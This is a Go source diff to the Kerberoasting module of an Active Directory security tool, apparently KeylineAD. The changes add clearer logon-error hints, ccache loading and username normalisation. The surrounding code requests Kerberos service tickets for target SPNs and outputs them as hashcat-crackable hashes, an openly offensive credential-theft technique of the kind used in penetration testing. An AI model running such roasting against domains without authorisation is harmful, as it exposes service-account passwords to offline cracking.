@@ -10,11 +10,12 @@ import (
 	"encoding/hex"
 	"fmt"
 	"strings"
+	"time"
 
+	"github.com/Adarsh-S-R/KeylineAD/internal/krb"
 	"github.com/Adarsh-S-R/KeylineAD/internal/model"
 	"github.com/jcmturner/gokrb5/v8/client"
 	"github.com/jcmturner/gokrb5/v8/config"
-	"github.com/jcmturner/gokrb5/v8/credentials"
 )
 
 // Target is one SPN to roast and the sAMAccountName of the account that owns it. The KDC never
@@ -52,27 +53,32 @@ func Roast(cfg *model.ScanConfig, targets []Target) ([]Hash, []Failure) {
 	}
 
 	var cl *client.Client
+	hint := "" // added to a failed logon
 	switch {
 	case cfg.CCachePath != "":
-		cc, err := credentials.LoadCCache(cfg.CCachePath)
+		cc, err := krb.LoadCCache(cfg.CCachePath, time.Now())
 		if err != nil {
-			return nil, []Failure{{Err: fmt.Errorf("load ccache: %w", err)}}
+			return nil, []Failure{{Err: fmt.Errorf("--ccache: %w", err)}}
 		}
+		hint = krb.RealmHint(cc, cfg.Domain)
 		cl, err = client.NewFromCCache(cc, kconf)
 		if err != nil {
-			return nil, []Failure{{Err: fmt.Errorf("ccache client: %w", err)}}
+			return nil, []Failure{{Err: fmt.Errorf("ccache client: %w%s", err, hint)}}
 		}
 	case cfg.NTHash != "":
 		return nil, []Failure{{Err: fmt.Errorf("kerberoast needs a password or --ccache: an NT hash alone can't derive the RC4 Kerberos key through this client's API")}}
 	case cfg.Password != "":
-		cl = client.NewWithPassword(cfg.Username, strings.ToUpper(cfg.Domain), cfg.Password, kconf, client.DisablePAFXFAST(true))
+		cl = client.NewWithPassword(principalName(cfg.Username, cfg.Domain), strings.ToUpper(cfg.Domain), cfg.Password, kconf, client.DisablePAFXFAST(true))
 	default:
 		return nil, []Failure{{Err: fmt.Errorf("kerberoast needs --password or --ccache")}}
 	}
 	defer cl.Destroy()
 
 	if err := cl.Login(); err != nil {
-		return nil, []Failure{{Err: fmt.Errorf("kerberos AS-REQ failed: %w", err)}}
+		if strings.Contains(err.Error(), "KDC_ERR_C_PRINCIPAL_UNKNOWN") {
+			hint = fmt.Sprintf(" (the domain %s has no logon name %q; use the sAMAccountName of one of its accounts)", cfg.Domain, cl.Credentials.UserName())
+		}
+		return nil, []Failure{{Err: fmt.Errorf("kerberos AS-REQ failed: %w%s", err, hint)}}
 	}
 
 	var hashes []Hash
@@ -80,6 +86,9 @@ func Roast(cfg *model.ScanConfig, targets []Target) ([]Hash, []Failure) {
 	for _, t := range targets {
 		tkt, _, err := cl.GetServiceTicket(t.SPN)
 		if err != nil {
+			if hint != "" {
+				err = fmt.Errorf("%w%s", err, hint)
+			}
 			fails = append(fails, Failure{SPN: t.SPN, Err: err})
 			continue
 		}
@@ -91,6 +100,23 @@ func Roast(cfg *model.ScanConfig, targets []Target) ([]Hash, []Failure) {
 		hashes = append(hashes, Hash{SAMAccountName: t.Account, SPN: t.SPN, EType: tkt.EncPart.EType, Hashcat: h})
 	}
 	return hashes, fails
+}
+
+// principalName is the name to ask the KDC of domain for: the logon name alone. Kerberos knows
+// neither DOMAIN\user nor the domain part of user@domain, which the realm already says. Another
+// suffix stays: it may be one of the userPrincipalName suffixes the domain uses.
+func principalName(username, domain string) string {
+	name := strings.TrimSpace(username)
+	if _, user, ok := strings.Cut(name, `\`); ok {
+		return user
+	}
+	if user, suffix, ok := strings.Cut(name, "@"); ok {
+		// Without a dot it is the domain's NetBIOS name.
+		if suffix = strings.TrimSuffix(suffix, "."); !strings.Contains(suffix, ".") || strings.EqualFold(suffix, strings.TrimSuffix(domain, ".")) {
+			return user
+		}
+	}
+	return name
 }
 
 // aesChecksumLen is the truncated HMAC-SHA1-96 that ends an RFC 3962 (AES) ciphertext.
